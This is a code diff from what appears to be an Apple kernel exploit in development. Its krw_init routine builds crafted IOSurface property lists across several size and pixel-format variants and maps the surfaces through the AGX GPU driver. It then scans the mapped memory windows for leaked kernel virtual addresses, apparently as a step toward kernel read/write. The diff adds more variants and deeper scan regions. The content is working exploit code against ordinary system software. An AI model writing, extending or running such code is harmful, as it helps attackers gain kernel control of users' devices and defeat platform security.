@@ -82,7 +82,12 @@ static NSString *normal_xml(void) {
            "</dict></plist>\n";
 }
 
-static NSString *build_p0_xml(int sliceCount, int bytesPerRow, int planeSize) {
+static NSString *build_p0_xml_ex(int sliceCount,
+                                 int bytesPerRow,
+                                 int planeSize,
+                                 int allocSize,
+                                 int bytesPerElement,
+                                 uint32_t pixelFormat) {
     return [NSString stringWithFormat:
            @"<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n"
            "<!DOCTYPE plist PUBLIC \"-//Apple//DTD PLIST 1.0//EN\" "
@@ -90,18 +95,19 @@ static NSString *build_p0_xml(int sliceCount, int bytesPerRow, int planeSize) {
            "<plist version=\"1.0\"><dict>"
            "<key>IOSurfaceWidth</key><integer>64</integer>"
            "<key>IOSurfaceHeight</key><integer>64</integer>"
-           "<key>IOSurfaceBytesPerElement</key><integer>4</integer>"
-           "<key>IOSurfacePixelFormat</key><integer>1111970369</integer>"
-           "<key>IOSurfaceAllocSize</key><integer>65536</integer>"
+           "<key>IOSurfaceBytesPerElement</key><integer>%d</integer>"
+           "<key>IOSurfacePixelFormat</key><integer>%u</integer>"
+           "<key>IOSurfaceAllocSize</key><integer>%d</integer>"
            "<key>IOSurfaceSliceCount</key><integer>%d</integer>"
            "<key>IOSurfacePlaneInfo</key><array><dict>"
            "<key>IOSurfacePlaneWidth</key><integer>64</integer>"
            "<key>IOSurfacePlaneHeight</key><integer>64</integer>"
-           "<key>IOSurfacePlaneBytesPerElement</key><integer>4</integer>"
+           "<key>IOSurfacePlaneBytesPerElement</key><integer>%d</integer>"
            "<key>IOSurfacePlaneBytesPerRow</key><integer>%d</integer>"
            "<key>IOSurfacePlaneSize</key><integer>%d</integer>"
            "</dict></array></dict></plist>\n",
-           sliceCount, bytesPerRow, planeSize];
+           bytesPerElement, pixelFormat, allocSize, sliceCount,
+           bytesPerElement, bytesPerRow, planeSize];
 }
 
 static uint32_t create_surface(io_connect_t conn, NSString *xml, kern_return_t *out_kr) {
@@ -369,21 +375,30 @@ int krw_init(void) {
         int slices;
         int bpr;
         int planeSz;
+        int allocSz;
+        int bpe;
+        uint32_t pixFmt;
+        bool deepScan;
     } p0_variant_t;
 
     const p0_variant_t variants[] = {
-        { "P0_base",   4, 256, 16384 },
-        { "P0_slice2", 2, 256, 16384 },
-        { "P0_bpr512", 4, 512, 32768 },
-        { "P0_slice8", 8, 256, 16384 },
-        { "P0_bpr128", 4, 128,  8192 },
-        { "P0_slice1", 1, 256, 16384 },
+        { "P0_base",       4, 256, 16384,  65536, 4, 1111970369U, true  },
+        { "P0_fmt_16",     4, 256, 16384,  65536, 2, 1278226488U, true  },
+        { "P0_alloc_128k", 4, 512, 32768, 131072, 4, 1111970369U, true  },
+        { "P0_alloc_256k", 4, 512, 65536, 262144, 4, 1111970369U, false },
+        { "P0_slice2",     2, 256, 16384,  65536, 4, 1111970369U, false },
+        { "P0_slice8",     8, 256, 16384,  65536, 4, 1111970369U, false },
     };
 
     uint64_t observedKva = 0;
 
     for (size_t i = 0; i < sizeof(variants) / sizeof(variants[0]); i++) {
-        NSString *xml = build_p0_xml(variants[i].slices, variants[i].bpr, variants[i].planeSz);
+        NSString *xml = build_p0_xml_ex(variants[i].slices,
+                                        variants[i].bpr,
+                                        variants[i].planeSz,
+                                        variants[i].allocSz,
+                                        variants[i].bpe,
+                                        variants[i].pixFmt);
         kern_return_t pKr = KERN_SUCCESS;
         uint32_t sid = create_surface(gConn, xml, &pKr);
         if (sid == 0) {
@@ -419,27 +434,35 @@ int krw_init(void) {
         uint64_t span = 0;
         kern_return_t mapKr = KERN_FAILURE;
         uint64_t ga = agx_map_single(sid, &ac, &span, &mapKr);
-        observer_log(@"%s sid=%u (sl=%d bpr=%d psz=%d) -> ga=0x%llx span=0x%llx mapKr=0x%x",
+        observer_log(@"%s sid=%u (sl=%d bpr=%d psz=%d alloc=0x%zx fmt=%u) -> ga=0x%llx span=0x%llx mapKr=0x%x",
                      variants[i].label, sid, variants[i].slices, variants[i].bpr, variants[i].planeSz,
-                     ga, span, mapKr);
+                     alloc, variants[i].pixFmt, ga, span, mapKr);
 
         if (ga != 0 && ac != 0) {
-            char t18[32], t38[32], tTail[32];
+            char t18[32], t38[32];
             snprintf(t18, sizeof(t18), "%s:win18k", variants[i].label);
             snprintf(t38, sizeof(t38), "%s:win38k", variants[i].label);
-            snprintf(tTail, sizeof(tTail), "%s:tail38", variants[i].label);
 
-            if (strcmp(variants[i].label, "P0_base") == 0) {
-                char t18Near[32], t38Near[32];
-                snprintf(t18Near, sizeof(t18Near), "%s:near18k", variants[i].label);
-                snprintf(t38Near, sizeof(t38Near), "%s:near38k", variants[i].label);
-                scan_surface_window(buf, 0x18010, 0x180b0, 0x8, t18Near, ga, 24, &observedKva);
-                scan_surface_window(buf, 0x37ff0, 0x38030, 0x8, t38Near, ga, 24, &observedKva);
-            } else {
-                scan_surface_window(buf, 0x18000, 0x180c0, 0x8, t18, ga, 12, &observedKva);
-                scan_surface_window(buf, 0x37fe0, 0x38040, 0x8, t38, ga, 12, &observedKva);
+            scan_surface_window(buf, 0x18000, 0x180c0, 0x8, t18, ga, 12, &observedKva);
+            scan_surface_window(buf, 0x37fe0, 0x38040, 0x8, t38, ga, 12, &observedKva);
+
+            if (variants[i].deepScan) {
+                char tHdr[32], tMid[32], tHi[32];
+                snprintf(tHdr, sizeof(tHdr), "%s:hdr", variants[i].label);
+                snprintf(tMid, sizeof(tMid), "%s:mid18k", variants[i].label);
+                snprintf(tHi, sizeof(tHi), "%s:hi38_40", variants[i].label);
+
+                scan_surface_window(buf, 0x00000, 0x00400, 0x10, tHdr, ga, 16, &observedKva);
+                scan_surface_window(buf, 0x17f00, 0x18200, 0x20, tMid, ga, 16, &observedKva);
+                scan_surface_window(buf, 0x38040, 0x40000, 0x100, tHi, ga, 16, &observedKva);
+
+                if (alloc > 0x40000) {
+                    char tExt[32];
+                    snprintf(tExt, sizeof(tExt), "%s:ext40", variants[i].label);
+                    int64_t endExt = (int64_t)(alloc & ~0x7ULL);
+                    scan_surface_window(buf, 0x40000, endExt, 0x400, tExt, ga, 16, &observedKva);
+                }
             }
-            scan_surface_window(buf, 0x38040, 0x38400, 0x20, tTail, ga, 12, &observedKva);
 
             if (gSurf) CFRelease(gSurf);
             if (gAgxConn) IOServiceClose(gAgxConn);
